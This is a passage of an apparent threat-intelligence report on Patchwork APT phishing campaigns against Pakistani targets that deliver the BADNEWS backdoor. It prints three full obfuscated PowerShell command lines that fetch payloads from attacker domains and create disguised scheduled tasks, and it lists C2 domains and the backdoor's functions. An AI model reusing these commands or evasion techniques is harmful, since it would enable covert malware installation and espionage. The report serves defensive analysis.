+<div class="competitor-hub-article-intro__meta-value k2-body2">Patchwork, APT, Threat Intelligence, Open Directory, Phishing, SouthAsia</div>
+</div>
+<div class="competitor-hub-article-intro__meta-item">
+<div class="competitor-hub-article-intro__meta-label k2-body2">Intended readership</div>
+<div class="competitor-hub-article-intro__meta-value k2-body2">Cybersecurity analysts and corporate security teams, malware analysts and incident responders, cyber threat intelligence researchers and threat hunters, cyber investigators and digital forensics specialists, Computer Emergency Response Teams (CERTs), law enforcement investigators and cybercrime units</div>
+</div>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-article-section">
+<h2 class="competitor-hub-article-section__title k2-title-h3">Introduction</h2>
+<div class="competitor-hub-article-section__modules">
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">The Group-IB Threat Intelligence Team has identified two exposed workspaces attributed with high confidence to the India-nexus threat actor known as Patchwork. Left publicly accessible through open directories, these workspaces provided visibility into the group’s hands-on operations targeting government entities, telecommunications companies, and internet service providers in Pakistan and other neighboring countries.</p>
+<p class="k2-body2">The first open directory contained hundreds of scripts for reconnaissance, credential attacks and exploitation attempts against public-facing systems. Many of these scripts performed similar functions, with the observed activity resulting in limited confirmed access. The second directory contained password lists prepared for a brute-force attack. Notably, files left in the larger workspace linked its operators to a series of phishing campaigns delivering the BADNEWS backdoor, a malware family associated with Patchwork.</p>
+<p class="k2-body2">Analysis of these campaigns revealed how Patchwork leveraged compromised mailboxes, stolen genuine documents as decoys, DLL side-loading and C2 servers hidden behind cover websites. Overlaps in infrastructure enabled Group-IB researchers to identify additional linked campaigns targeting other countries, extending the scope of the investigation beyond the initially exposed workspaces. The findings provide a deeper understanding of how Patchwork conducts its operations and the infrastructure supporting its cyberespionage activities.</p>
+</div>
+</div>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-article-section">
+<h2 class="competitor-hub-article-section__title k2-title-h3">Key discoveries</h2>
+<div class="competitor-hub-article-section__modules">
+<div class="checklist-card checklist-card--emphasized">
+<div class="checklist-card__items">
+<div class="checklist-card__item">
+<span class="checklist-card__icon"></span>
+<div class="checklist-card__text k2-subtitle2">Discovery of two exposed Patchwork workspaces, offering a rare visibility into the group's operational practices and tooling used to target government, telecommunications and internet service provider networks.</div>
+</div>
+<div class="checklist-card__item">
+<span class="checklist-card__icon"></span>
+<div class="checklist-card__text k2-subtitle2">Evidence from the operators’ own files linking the exposed workspaces to Patchwork’s phishing campaigns, connecting the group's hands-on intrusion attempts with its phishing operations.</div>
+</div>
+<div class="checklist-card__item">
+<span class="checklist-card__icon"></span>
+<div class="checklist-card__text k2-subtitle2">A series of linked phishing campaigns using a consistent infection chain to deliver the BADNEWS backdoor, with targeting extending across multiple countries around the Indian subcontinent.</div>
+</div>
+<div class="checklist-card__item">
+<span class="checklist-card__icon"></span>
+<div class="checklist-card__text k2-subtitle2">The reuse of compromised mailboxes and stolen legitimate documents in subsequent phishing campaigns, leveraging trusted organizational assets to target additional victims.</div>
+</div>
+<div class="checklist-card__item">
+<span class="checklist-card__icon"></span>
+<div class="checklist-card__text k2-subtitle2">Infrastructure overlaps between the campaigns revealed fresh Patchwork command-and-control (C2) servers not yet associated with observed attack activity.</div>
+</div>
+</div>
+</div>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-article-section">
+<h2 class="competitor-hub-article-section__title k2-title-h3">Patchwork: Threat Intelligence Overview</h2>
+<div class="competitor-hub-article-section__modules">
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">Group-IB customers can access comprehensive and up-to-date intelligence on Patchwork — including infrastructure, tooling, indicators, and activity tracking — via the <a href="https://tap.group-ib.com/ta/actors?ta=05254c754eb71f398538d7e748b7d4b58c9646a0">Group-IB Threat Intelligence Portal</a>.</p>
+<p class="k2-body2">Additional technical details on the malware referenced in this report are also available through Group-IB’s <a href="https://www.group-ib.com/tools/malware-reports/">Malware Database</a> and <a href="https://www.group-ib.com/resources/knowledge-hub/malware-detonation-platform/">Malware Detonation Platform</a>, providing behavioural analysis and sandbox reports for known samples.</p>
+<p class="k2-body2">For further insights into Patchwork’s operations, Group-IB Threat Intelligence customers can access the following campaign-specific intelligence reports and malware analysis:</p>
+<ul>
+<li><a href="https://tap.group-ib.com/ta/actors?section=common&amp;is_published=1&amp;q=Patchwork&amp;ta=05254c754eb71f398538d7e748b7d4b58c9646a0">Patchowk</a></li>
+<li><a href="https://tap.group-ib.com/malware/reports/cdb2ab91f9a342ec1632112b73251b225abbc002">BADNEWS</a></li>
+</ul>
+</div>
+</div>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-article-section">
+<h2 class="competitor-hub-article-section__title k2-title-h3">Threat Actor Profile</h2>
+<div class="competitor-hub-article-section__modules">
+<div class="competitor-hub-section competitor-hub-section--image">
+
+</div>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-article-section">
+<h2 class="competitor-hub-article-section__title k2-title-h3">Malware Profile</h2>
+<div class="competitor-hub-article-section__modules">
+<div class="competitor-hub-section competitor-hub-section--image">
+
+</div>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-article-section">
+<h2 class="competitor-hub-article-section__title k2-title-h3">Technical Analysis</h2>
+<div class="competitor-hub-article-section__modules">
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">The activity involved hands-on intrusion attempts and multiple phishing campaigns targeting government entities, telecommunications companies and internet service providers in Pakistan throughout 2026, with additional linked phishing campaigns targeting other countries. This targeting comes in alignment with Patchwork’s long-standing focus on Pakistan.</p>
+<p class="k2-body2">The phishing attacks follow similar patterns and align with the infection chains previously observed in Patchwork attacks, starting with a phishing email, often sent from a compromised mailbox, that delivers a RAR archive, usually password-protected, containing a malicious LNK file. Once opened, the LNK file runs an obfuscated PowerShell command that displays a decoy document, downloads a legitimate executable together with a malicious DLL and creates a scheduled task that runs the executable every minute, which side-loads the DLL and provides the adversary with remote control of the system through the BADNEWS backdoor.</p>
+<p class="k2-body2">Although the lures, delivery domains and side-loaded executables varied across the campaigns, the execution steps and the final payload remained mostly the same. Beyond the phishing campaigns, analysis of the exposed workspaces revealed that Patchwork operators also conducted reconnaissance, credential attacks and exploitation attempts against public-facing mail servers, web applications and network devices.</p>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--image">
+
+<div class="competitor-hub-image__caption k2-body3">Figure 1. Overview of the Infection Chain</div>
+</div>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-article-section">
+<h2 class="competitor-hub-article-section__title k2-title-h3">Phishing Campaigns</h2>
+<div class="competitor-hub-article-section__modules">
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">The phishing campaigns we analyzed used a variety of lures but shared a consistent sequence of delivery, execution, persistence and command and control, hence we track them as related activity. Based on these similarities, we track the campaigns as related activity. This section documents the stages of the infection chain as depicted in Figure 1.</p>
+</div>
+</div>
+<h3 class="article-subheading article-subheading--accent k2-title-h5">Phishing Emails</h3>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">The emails we recovered had been sent from compromised mailboxes of legitimate organizations and were written as routine business correspondence, asking the recipient to confirm a submission, verify a list or proceed with a piece of work without delay. Each email gave the password for a RAR archive in its body, and the archive was either attached to the email or, more often, hosted on a staging server and linked in the email. Because the archive is encrypted, automated inspection of the LNK file inside it may be limited.</p>
+</div>
+</div>
+<div class="article-slider">
+<div class="article-slider__swiper swiper">
+<div class="swiper-wrapper">
+<div class="swiper-slide article-slider__slide">
+<div class="article-slider__image">
+
+</div>
+<div class="article-slider__caption k2-body2">Figure 2. Example of a phishing email sent from a compromised mailbox, with the archive password in its body.</div>
+</div>
+<div class="swiper-slide article-slider__slide">
+<div class="article-slider__image">
+
+</div>
+<div class="article-slider__caption k2-body2">Figure 2. Example of a phishing email sent from a compromised mailbox, with the archive password in its body.</div>
+</div>
+<div class="swiper-slide article-slider__slide">
+<div class="article-slider__image">
+
+</div>
+<div class="article-slider__caption k2-body2">Figure 2. Example of a phishing email sent from a compromised mailbox, with the archive password in its body.</div>
+</div>
+</div>
+<button aria-label="Previous slide" class="article-slider__nav article-slider__nav--prev" type="button"></button>
+<button aria-label="Next slide" class="article-slider__nav article-slider__nav--next" type="button"></button>
+</div>
+<div class="article-slider__pagination"></div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">The lures covered a narrow range of themes: official letters and notices, cybersecurity advisories, internal reports and support records, event invitations, and application forms for staff schemes. In the linked campaigns aimed at other countries, the same approach was applied to Chinese-language research, conference and energy-sector documents and to a document written for recipients in Sri Lanka.</p>
+</div>
+</div>
+<h3 class="article-subheading article-subheading--accent k2-title-h5">Malicious LNK Files</h3>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">Each archive contains a single LNK file named after a corresponding decoy document that is subsequently downloaded and displayed to the user. However, the LNK file points to a command interpreter rather than a document. Opening it runs an obfuscated command line. Although the obfuscation techniques varied between campaigns, the commands followed a consistent sequence of actions:</p>
+<ol>
+<li>Suppresses PowerShell progress output by setting <code>$ProgressPreference</code> to <code>SilentlyContinue</code>.</li>
+<li>Downloads the decoy PDF from the delivery domain and opens it.</li>
+<li>Downloads an executable, a malicious DLL and the two Visual C++ runtime libraries, <code>msvcp140.dll</code> and <code>vcruntime140.dll</code>, under non descriptive file names, and drops them in <code>C:\Users\Public</code> or <code>C:\Windows\Tasks</code>. In some campaigns an additional data file holding the encrypted payload is downloaded as well.</li>
+<li>Copies the decoy PDF into the current working directory, which is the folder the LNK file was opened from.</li>
+<li>Creates a scheduled task that runs the executable every minute.</li>
+<li>Deletes the LNK file from that same folder through a wildcard built from the last character of its own name, such as <code>*6.?n?</code>, so that the extracted LNK file is replaced by the decoy PDF. The archive itself is not modified.</li>
+</ol>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--image">
+
+<div class="competitor-hub-image__caption k2-body3">Figure 3. Malicious LNK file execution flow, illustrating background payload deployment and victim-facing decoy activity.</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">We observed three variants of this command.</p>
+</div>
+</div>
+<h4 class="article-subheading article-subheading--accent k2-title-h5">Variant #1: Direct PowerShell Command</h4>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">The most common variant, used in the campaigns against Pakistan, calls <code>powershell.exe</code> directly, in some cases with the <code>-w 1</code> argument to hide its window. Cmdlet aliases are split with empty quotes, so that <code>iw''r</code> stands for <code>Invoke-WebRequest</code>, <code>s''ap''s</code> for <code>Start-Process</code> and <code>r''en </code>for <code>Rename-Item</code>, while <code>schtasks</code> is never written out and is resolved at run time through <code>&amp;(g''cm sch*)</code>. The protocol, the delivery domain and the staging folder are held in separate variables, so no complete URL appears in the command, and each file is fetched from a short two-part path and saved under a two-letter name before being renamed.</p>
+<pre>"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"
+ $ProgressPreference='SilentlyContinue';$a='https:';$b='C:\Users\Public';$d='paksecure.org';
+iw''r $a//$d/q3/C2 -o $b\Advisory_2026.pdf;s''ap''s $b\Advisory_2026.pdf;
+iw''r -o $b\la $a//$d/q6/en;r''en $b\la $b\cef_frame.exe;iw''r -o $b\le $a//$d/q5/D7;r''en $b\le $b\cef_frame.dll;iw''r -o $b\lx $a//$d/q8/EV;r''en $b\lx $b\vcruntime140.dll;iw''r -o $b\ll $a//$d/q7/GW;r''en $b\ll $b\msvcp140.dll;c''p''i $b\Advisory_2026.pdf -d .;&amp;(g''cm sch*) /c''r''e''a''te /''S''c minute /''tn MicrosoftEdgeUpdateTask /t''r $b\cef_frame /f;r''m *6.?n?;</pre>
+</div>
+</div>
+<h4 class="article-subheading article-subheading--accent k2-title-h5">Variant #2: Indirect PowerShell Lookup and Padded Extensions</h4>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">The second variant appeared in the linked campaigns aimed at other countries. It starts from <code>cmd.exe</code>, in some cases launched through <code>conhost.exe</code>, and locates PowerShell with <code>where p*s*ll.?x?</code>, so that the string <code>powershell.exe</code> never appears on the command line. Downloads use <code>wg''et</code> with the <code>https</code> scheme itself split by quotes, and each file is fetched from a longer path that ends in a UUID. The files are saved with extensions padded with filler letters, such as <code>.ezxzez</code>, <code>.dylyly</code> and <code>.dzlzlz</code>, and their real names are restored by stripping those letters out.</p>
+<pre>cmd /c for /F %i in ('where p*s*ll.?x?') do %i -c $ProgressPreference = 'SilentlyContinue';$c='C:\Users'; [...] wg''et ht''tps://fysat.org/m3/31/9e663f77-a373-47d1-993a-b005d6be844e -OutFile $c\Public\cef_demo.ezxzez -UseB;g''c''i $c\Public\cef_demo.ezxzez ^| r''e''n -N {$_.Name -replace 'z',''}; [...] sc''hta''sks /c''r''ea''te /''S''c minute /''t''n'' GoogleUpdateTaskMachineBA /t''r $c\Public\cef_demo /f;ge''t-chi''ldite''m *6.?n? ^| r''i;</pre>
+</div>
+</div>
+<h4 class="article-subheading article-subheading--accent k2-title-h5">Variant #3: Proxy Execution Through Pester.bat</h4>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">In the third variant, also seen in a linked campaign outside Pakistan, the command line first calls <code>Pester.bat</code>, a batch file that ships with the Pester testing module included in Windows PowerShell, and chains the rest of the command behind it, before locating PowerShell with the same <code>where</code> lookup. Inside PowerShell, the operators create an alias named <code>john</code> for <code>wget</code> and use it for every download, keep intermediate objects in variables created with <code>New-Variable</code>, and build the scheduled task with PowerShell’s own task cmdlets, using a trigger that fires one minute after installation and then repeats every minute.</p>
+<pre>C:\Windows\system32\cmd.exe /c ""C:\Program Files\WindowsPowerShell\Modules\Pester\3.4.0\bin\Pester.bat" ;cmd /c for /F %i in ('where p*s*ll.?x?') do %i -c $ProgressPreference = 'SilentlyContinue';$b='C:\Users';$c='https:';set-ali''as john wget;john $c//navalinfo.org/c1/512deef6-48c2-478c-8a3d-8fca604889f9 -OutFile $b\Public\84578.pdf;sa''ps $b\Public\84578.pdf;john $c//navalinfo.org/c9/ec07ffc5-56b3-4315-b18c-975f2ed52f66 -OutFile $b\Public\vlc.ezxzez;$f=g''c''i $b\Public\vlc.ezxzez;r''e''n $f.Fullname ($f.Name -replace 'z','');john $c//navalinfo.org/c5/14cd6232-d786-424d-99fe-c7a4fd4df4a8 -OutFile $b\Public\libvlc.dzlzlz;$g=g''c''i $b\Public\libvlc.dzlzlz;r''e''n $g.Fullname ($g.Name -replace 'z','');john $c//navalinfo.org/c6/0937fd99-d39d-4c17-9624-b1caa0d1fa4c -OutFile $b\Public\msvcp140.dzlzlz;n''v -n h -va (g''c''i $b\Public\msvcp140.dzlzlz);r''e''n $h.Fullname ($h.Name -replace 'z','');john $c//navalinfo.org/c8/051eec9f-dc9e-408d-a1cb-7bbb66f3f862 -OutFile $b\Public\vcruntime140.dzlzlz;n''v -n e -va (g''c''i $b\Public\vcruntime140.dzlzlz);r''e''n $e.Fullname ($e.Name -replace 'z','');john $c//navalinfo.org/c7/d8ea08d3-6356-43af-9e50-7ebef6e3a0e9 -OutFile $b\Public\sys.ini;c''p''i $b\Public\84578.pdf -destination .;n''v -n us -va ([System.Security.Principal.WindowsIdentity]::GetCurrent().Name);n''v -n tr -va (New-Schedu''ledTaskT''rigger -Once -At (Get-Date).AddMinutes(1) -RepetitionInterval (New-TimeSpan -Minutes 1) -RepetitionDuration (New-TimeSpan -Days 365));n''v -n ac -va (New-Sche''duledTas''kAct''ion -Ex vlc -WorkingDirectory $b\Public);n''v -n pr -va (New-Schedu''ledTas''kPrin''cipal -UserId $us);Register-Sche''duledTa''sk -TaskName GoogleUpdateTask -Tri $tr -Action $ac -Principal $pr;e''r''a''s''e *8.?n?"</pre>
+</div>
+</div>
+<h3 class="article-subheading article-subheading--accent k2-title-h5">Decoy Documents</h3>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">Many of the decoys were genuine documents obtained from compromised mailboxes, which made the emails appear credible to recipients who work with the same systems, partners or authorities. In one case the operators reused an internal letter that was several years old and modified only the accompanying email to present the document as part of a current request. The decoys themselves were non-malicious PDF files with no scripts, links, or embedded malicious content. Their purpose was to maintain the recipient’s attention while the malicious payload was staged.</p>
+</div>
+</div>
+<div class="article-slider">
+<div class="article-slider__swiper swiper">
+<div class="swiper-wrapper">
+<div class="swiper-slide article-slider__slide">
+<div class="article-slider__image">
+
+</div>
+<div class="article-slider__caption k2-body2">Figure 4. Examples of decoy documents shown to victims.</div>
+</div>
+<div class="swiper-slide article-slider__slide">
+<div class="article-slider__image">
+
+</div>
+<div class="article-slider__caption k2-body2">Figure 4. Examples of decoy documents shown to victims.</div>
+</div>
+<div class="swiper-slide article-slider__slide">
+<div class="article-slider__image">
+
+</div>
+<div class="article-slider__caption k2-body2">Figure 4. Examples of decoy documents shown to victims.</div>
+</div>
+<div class="swiper-slide article-slider__slide">
+<div class="article-slider__image">
+
+</div>
+<div class="article-slider__caption k2-body2">Figure 4. Examples of decoy documents shown to victims.</div>
+</div>
+<div class="swiper-slide article-slider__slide">
+<div class="article-slider__image">
+
+</div>
+<div class="article-slider__caption k2-body2">Figure 4. Examples of decoy documents shown to victims.</div>
+</div>
+<div class="swiper-slide article-slider__slide">
+<div class="article-slider__image">
+
+</div>
+<div class="article-slider__caption k2-body2">Figure 4. Examples of decoy documents shown to victims.</div>
+</div>
+<div class="swiper-slide article-slider__slide">
+<div class="article-slider__image">
+
+</div>
+<div class="article-slider__caption k2-body2">Figure 4. Examples of decoy documents shown to victims.</div>
+</div>
+<div class="swiper-slide article-slider__slide">
+<div class="article-slider__image">
+
+</div>
+<div class="article-slider__caption k2-body2">Figure 4. Examples of decoy documents shown to victims.</div>
+</div>
+</div>
+<button aria-label="Previous slide" class="article-slider__nav article-slider__nav--prev" type="button"></button>
+<button aria-label="Next slide" class="article-slider__nav article-slider__nav--next" type="button"></button>
+</div>
+<div class="article-slider__pagination"></div>
+</div>
+<h3 class="article-subheading article-subheading--accent k2-title-h5">Persistence and DLL Side-Loading</h3>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">Persistence relied on a scheduled task that runs the downloaded executable every minute. The tasks were named after Google and Microsoft update services, and across the campaigns we observed <code>GoogleReport</code>, <code>MicrosoftEdgeUpdateTask</code>, <code>GoogleTaskMachineQ</code>, <code>GoogleUpdateTaskMachineBA</code>, <code>GoogleUpdateTask</code> and <code>GoogleErrorReport</code>.</p>
+<p class="k2-body2">The executable started by the task is either a legitimately signed program, such as programs signed by Tencent and NVIDIA (legitimate software misused by the operators without the involvement of its publishers), or a file carrying the name of a familiar Windows or third-party component, and in each case it loads a malicious DLL placed in the same folder. The pairs we observed are listed below.</p>
+</div>
+</div>
+<div class="article-table article-table--scroll">
+<div class="article-table__scroller">
+<table class="article-table__table">
+<thead>
+<tr>
+<th class="k2-subtitle3" dir="auto">Executable</th>
+<th class="k2-subtitle3" dir="auto">Side-loaded DLL</th>
+<th class="k2-subtitle3" dir="auto">Additional payload file</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td class="k2-body3" dir="auto">cef_frame.exe</td>
+<td class="k2-body3" dir="auto">cef_frame.dll</td>
+<td class="k2-body3" dir="auto">cef.md (in one campaign only)</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">cef_demo.exe</td>
+<td class="k2-body3" dir="auto">cef_frame.dll</td>
+<td class="k2-body3" dir="auto">Not used</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">NVIDIA_Share.exe</td>
+<td class="k2-body3" dir="auto">libcef.dll</td>
+<td class="k2-body3" dir="auto">Nvidia.png</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Cortana.exe</td>
+<td class="k2-body3" dir="auto">cortana.dll</td>
+<td class="k2-body3" dir="auto">Not used</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">SystemSettings.exe</td>
+<td class="k2-body3" dir="auto">SystemSettings.dll</td>
+<td class="k2-body3" dir="auto">readme.DAT</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">dpapimig.exe</td>
+<td class="k2-body3" dir="auto">SAMLIB.dll</td>
+<td class="k2-body3" dir="auto">Cisco.lib (in one campaign only)</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">java.exe</td>
+<td class="k2-body3" dir="auto">jli.dll</td>
+<td class="k2-body3" dir="auto">Update.dat</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">vlc.exe</td>
+<td class="k2-body3" dir="auto">libvlc.dll</td>
+<td class="k2-body3" dir="auto">sys.ini</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">Fondue.exe</td>
+<td class="k2-body3" dir="auto">APPWIZ.cpl</td>
+<td class="k2-body3" dir="auto">editor.dat</td>
+</tr>
+</tbody>
+</table>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">The malicious DLLs are loaders built with MinGW that imitate the genuine library, in one case by borrowing its export names, and in most cases the backdoor is never written to disk in readable form. We observed three ways of storing the payload:</p>
+<ol>
+<li>Encrypted inside the DLL itself and decrypted with <code>CryptDecrypt</code> and AES-256</li>
+<li>Hidden after the image data of a PNG file and decoded with XOR and RC4</li>
+<li>Kept in a separate data file that the executable reads into memory for the DLL to decrypt.</li>
+</ol>
+<p class="k2-body2">In all three cases the decrypted backdoor runs only in memory.</p>
+</div>
+</div>
+<h3 class="article-subheading article-subheading--accent k2-title-h5">BADNEWS Backdoor</h3>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">The final payload in nearly all campaigns was BADNEWS. On start it collects the computer name, machine GUID and firmware information, and it then queries <code>myexternalip[.]com</code> for the victim’s public IP address and <code>api.iplocation[.]net</code> for the country that address belongs to.</p>
+<p class="k2-body2">BADNEWS communicates over HTTPS POST with a path made of two random twelve-character segments ending in <code>.php</code>. It runs two beacon loops in parallel, one sending a <code>uid=</code> parameter every 2.5 seconds with six Base64 fields joined by a custom separator, and the other sending <code>cuud=</code> and <code>couth=</code> parameters every 3.5 seconds. The beacon paths we observed are listed below.</p>
+</div>
+</div>
+<div class="article-table article-table--scroll">
+<div class="article-table__scroller">
+<table class="article-table__table">
+<thead>
+<tr>
+<th class="k2-subtitle3" dir="auto">C2 domain</th>
+<th class="k2-subtitle3" dir="auto">Beacon path</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td class="k2-body3" dir="auto">secscience[.]org</td>
+<td class="k2-body3" dir="auto">/sXwc0Gznwd3F/C3gwzSFOY0YX.php</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">graypark[.]org</td>
+<td class="k2-body3" dir="auto">/sXwc0Gznwd3F/C3gwzSFOY0YX.php</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">metaslate[.]org</td>
+<td class="k2-body3" dir="auto">/uBF7J3Oasiut/pE7rAq5Rz02L.php</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">techmomentum[.]org</td>
+<td class="k2-body3" dir="auto">/SqX55Z32TtCh/oA3gW185qmtI.php</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">techoption[.]org</td>
+<td class="k2-body3" dir="auto">/tHjFCiMNw5Bs/H7OG7pFMzFh5.php</td>
+</tr>
+<tr>
+<td class="k2-body3" dir="auto">webmajic[.]org</td>
+<td class="k2-body3" dir="auto">/A2Di9b0OMuxQ/fh4rfnHdEOr4.php</td>
+</tr>
+</tbody>
+</table>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">Although the C2 servers issued no commands during our analysis, BADNEWS provides its operators with a well-established set of functions: running commands through <code>cmd.exe</code> and returning the output, listing directories, uploading files from the victim, downloading files and running downloaded executables, taking screenshots on request and logging keystrokes through a keyboard hook.</p>
+<p class="k2-body2">The linked campaigns targeting other countries delivered a modified build of the same family. In these chains the loader decrypts the additional data file into shellcode that maps the backdoor directly in memory, and the backdoor resolves the victim’s location through <code>api.ipify[.]org</code> and <code>ip2c[.]org</code> instead of the two services mentioned above. This build encrypts its traffic with Salsa20 and polls directory-style paths that do not end in <code>.php</code>, while keeping the command set and code structure of earlier BADNEWS samples.</p>
+</div>
+</div>
+<h3 class="article-subheading article-subheading--accent k2-title-h5">Victim Selection and Follow-on Activity</h3>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">During our analysis the infection chain ended with the beacons: the C2 servers accepted them, returned empty replies and delivered nothing further. Because the backdoor reports the victim’s public IP address and country with its first beacons and keeps beaconing whatever the result, we assess that the operators decide on the server side which victims are of interest, and the backdoor’s ability to download and run further files gives them the means to send additional tooling only to those victims.</p>
+<p class="k2-body2">The encrypted payload recovered in a November 2026 campaign was configured with a different C2 server (<code>asiannetmark[.]org</code>) separate from the server that received the beacons.</p>
+<p class="k2-body2">In another campaign we observed follow up operator activity after a victim is selected: a root certificate for GoProxy — an open-source proxy tool — was installed into the victim’s trusted root store and the system proxy settings were changed so that web traffic passed through a proxy on port 8080, which allows the operators to decrypt the victim’s HTTPS traffic and read the credentials and session data in it. Copies of <code>TrustedInstaller.exe</code> and <code>systeminfo.exe</code> were also placed on the machine without being run, which suggests preparation for further activity.</p>
+</div>
+</div>
+<h3 class="article-subheading article-subheading--accent k2-title-h5">Protego Downloader</h3>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">One of the linked campaigns delivered a different first payload. The executable started by its scheduled task, <code>msdtc32.exe</code>, is Protego, a small .NET downloader used by Patchwork, which was staged together with <code>msdtctm.dll</code> and a data file named <code>editor.dat</code>. Protego checks the victim’s public IP address through <code>api.ipify[.]org</code>, collects the machine’s hardware identifier and its list of installed software through WMI, and shows the victim a fake error message reading “Optional update delivery is not working” before sending POST requests to <code>wtechnote[.]org</code> at <code>/c019e2b6b055-48d2/a5c5a153b6caddd7.php</code>. The same fake error message was displayed in a later campaign that delivered BADNEWS, providing an additional indicator of a potential operational link between the two campaigns.</p>
+</div>
+</div>
+</div>
+</div>
+<div class="competitor-hub-section competitor-hub-article-section">
+<h2 class="competitor-hub-article-section__title k2-title-h3">Observed Campaigns</h2>
+<div class="competitor-hub-article-section__modules">
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">The following two campaigns illustrate how the previously described infection chain was implemented in practice. While the loader varied between campaigns, the remaining stages of the infection chain remained consistent.</p>
+</div>
+</div>
+<h4 class="article-subheading article-subheading--accent k2-title-h5">Campaign #1: Annual General Meeting Lure</h4>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">The first campaign involved an email asking its recipients to confirm their proxy submission for the annual general meeting of a Pakistani mobile operator. The email was sent from a compromised mailbox of another organization, and its body contained a link to <code>pksecure[.]org</code> together with the password for the archive. The link served <code>Ufone_annual_2026.rar</code>, which holds a single LNK file, <code>Ufone_annual_2026.lnk</code>, whose target is <code>powershell.exe</code> and which is set to run minimized.</p>
+</div>
+</div>
+<div class="article-slider">
+<div class="article-slider__swiper swiper">
+<div class="swiper-wrapper">
+<div class="swiper-slide article-slider__slide">
+<div class="article-slider__image">
+
+</div>
+</div>
+<div class="swiper-slide article-slider__slide">
+<div class="article-slider__image">
+
+</div>
+<div class="article-slider__caption k2-body2">Figure 5. Properties of the malicious LNK file and the obfuscated command stored in its target field.</div>
+</div>
+</div>
+<button aria-label="Previous slide" class="article-slider__nav article-slider__nav--prev" type="button"></button>
+<button aria-label="Next slide" class="article-slider__nav article-slider__nav--next" type="button"></button>
+</div>
+<div class="article-slider__pagination"></div>
+</div>
+<div class="competitor-hub-section competitor-hub-section--text">
+<div class="k2-body2"><p class="k2-body2">Opening the LNK file ran the direct PowerShell variant of the command, which downloaded the decoy and four other files from a second domain, <code>paksecure[.]org</code>, renamed them in <code>C:\Users\Public</code> and created a scheduled task named <code>GoogleReport</code>. The decoy, <code>Ufone_annual_2026.pdf</code>, was a genuine two-page meeting notice obtained from the compromised mailbox. The task runs <code>cef_frame.exe</code>, a legitimate executable signed by Tencent, which side-loads <code>cef_frame.dll</code>, a loader that exports <code>TbsAppInstance</code>, decrypts the BADNEWS backdoor stored inside it with <code>CryptDecrypt</code> and AES-256 and runs it in memory. The backdoor then beacons to <code>secscience[.]org</code>, whose origin server, <code>162.216.241[.]163</code>, also hosts <code>conteck[.]org</code>.</p>
+</div>
+</div>
+<div class="article-slider">
+<div class="article-slider__swiper swiper">
+<div class="swiper-wrapper">
+<div class="swiper-slide article-slider__slide">
+<div class="article-slider__image">
+
+</div>
+<div class="article-slider__caption k2-body2">Figure 6. Infection chain of the annual general meeting lure campaign.</div>
+</div>
+<div class="swiper-slide article-slider__slide">
+<div class="article-slider__image">
+
+</div>
+<div class="article-slider__caption k2-body2">Figure 7. Infrastructure overlaps between secscience[.]org and conteck[.]org, revealing shared hosting and associated infrastructure.</div>
+</div>
+</div>
+<button aria-label="Previous slide" class="article-slider__nav article-slider__nav--prev" type="button"></button>
+<button aria-label="Next slide" class="article-slider__nav article-slider__nav--next" type="button"></button>
+</div>
+<div class="article-slider__pagination"></div>
+</div>
+<h4 class="article-subheading article-subheading--accent k2-title-h5">#2 Network Incident Report Lure</h4>
+<div class="competitor-hub-section competitor-hub-section--text">
